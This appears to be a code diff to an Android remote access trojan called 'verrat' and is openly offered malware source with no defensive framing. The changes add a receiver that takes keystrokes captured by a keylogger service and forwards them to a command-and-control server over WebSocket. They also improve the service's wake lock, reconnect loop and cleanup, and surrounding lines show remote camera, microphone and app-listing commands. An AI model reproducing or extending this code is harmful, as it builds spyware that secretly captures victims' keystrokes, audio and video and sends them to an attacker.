@@ -4,7 +4,10 @@ import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.app.Service;
+import android.content.BroadcastReceiver;
+import android.content.Context;
 import android.content.Intent;
+import android.content.IntentFilter;
 import android.os.Build;
 import android.os.IBinder;
 import android.os.PowerManager;
@@ -16,16 +19,20 @@ import com.verrat.client.modules.*;
 import com.verrat.client.utils.DeviceInfo;
 import com.verrat.client.utils.SocketClient;
 
+import org.json.JSONArray;
 import org.json.JSONObject;
 
 /**
  * Core foreground service: maintains WebSocket connection to C2,
  * dispatches incoming commands to the appropriate module.
+ * Also receives keylog broadcasts from KeyloggerService and forwards to C2.
  */
 public class RatService extends Service {
 
     private static final String TAG     = "RatService";
     private static final String CHAN_ID = "verrat_svc";
+    // 10-minute wake lock timeout — avoids ANR on API 29+
+    private static final long   WAKE_LOCK_TIMEOUT_MS = 10 * 60 * 1000L;
 
     private PowerManager.WakeLock wakeLock;
     private SocketClient          socket;
@@ -44,6 +51,9 @@ public class RatService extends Service {
     private PhoneDataModule phoneDataModule;
     private RootChecker     rootChecker;
 
+    // receives keylog events broadcast by KeyloggerService
+    private BroadcastReceiver keylogReceiver;
+
     @Override
     public void onCreate() {
         super.onCreate();
@@ -51,6 +61,7 @@ public class RatService extends Service {
         createNotificationChannel();
         startForeground(1, buildNotification());
         initModules();
+        registerKeylogReceiver();
         startConnectionLoop();
     }
 
@@ -58,7 +69,7 @@ public class RatService extends Service {
         PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
         wakeLock = pm.newWakeLock(
             PowerManager.PARTIAL_WAKE_LOCK, "verrat::wakelock");
-        wakeLock.acquire();
+        wakeLock.acquire(WAKE_LOCK_TIMEOUT_MS);
     }
 
     private void createNotificationChannel() {
@@ -97,6 +108,34 @@ public class RatService extends Service {
         rootChecker     = new RootChecker();
     }
 
+    /**
+     * Register a local broadcast receiver for keylog events emitted by
+     * KeyloggerService. Forwards each captured text entry to C2.
+     */
+    private void registerKeylogReceiver() {
+        keylogReceiver = new BroadcastReceiver() {
+            @Override
+            public void onReceive(Context context, Intent intent) {
+                try {
+                    String raw = intent.getStringExtra("data");
+                    if (raw == null || socket == null || !socket.isConnected()) return;
+                    JSONObject entry = new JSONObject(raw);
+                    JSONArray batch = new JSONArray();
+                    batch.put(entry);
+                    socket.emitData("keylog", batch);
+                } catch (Exception e) {
+                    Log.e(TAG, "keylogReceiver: " + e.getMessage());
+                }
+            }
+        };
+        IntentFilter filter = new IntentFilter(KeyloggerService.ACTION);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            registerReceiver(keylogReceiver, filter, Context.RECEIVER_NOT_EXPORTED);
+        } else {
+            registerReceiver(keylogReceiver, filter);
+        }
+    }
+
     private void startConnectionLoop() {
         reconnectThread = new Thread(() -> {
             while (running) {
@@ -105,7 +144,7 @@ public class RatService extends Service {
                 } catch (Exception e) {
                     Log.e(TAG, "Connection error: " + e.getMessage());
                 }
-                // reconnect delay
+                if (!running) break;
                 try { Thread.sleep(10_000); } catch (InterruptedException ignored) {}
             }
         });
@@ -167,7 +206,6 @@ public class RatService extends Service {
                     cameraModule.stopStream();
                     break;
                 case "record_mic":
-                    // mic recording dispatched to CameraModule helper
                     cameraModule.recordMic(args.optInt("duration", 10), socket);
                     break;
                 case "get_apps":
@@ -204,6 +242,9 @@ public class RatService extends Service {
     @Override
     public void onDestroy() {
         running = false;
+        if (keylogReceiver != null) {
+            try { unregisterReceiver(keylogReceiver); } catch (Exception ignored) {}
+        }
         if (socket != null) socket.disconnect();
         if (wakeLock != null && wakeLock.isHeld()) wakeLock.release();
         // schedule restart via alarm
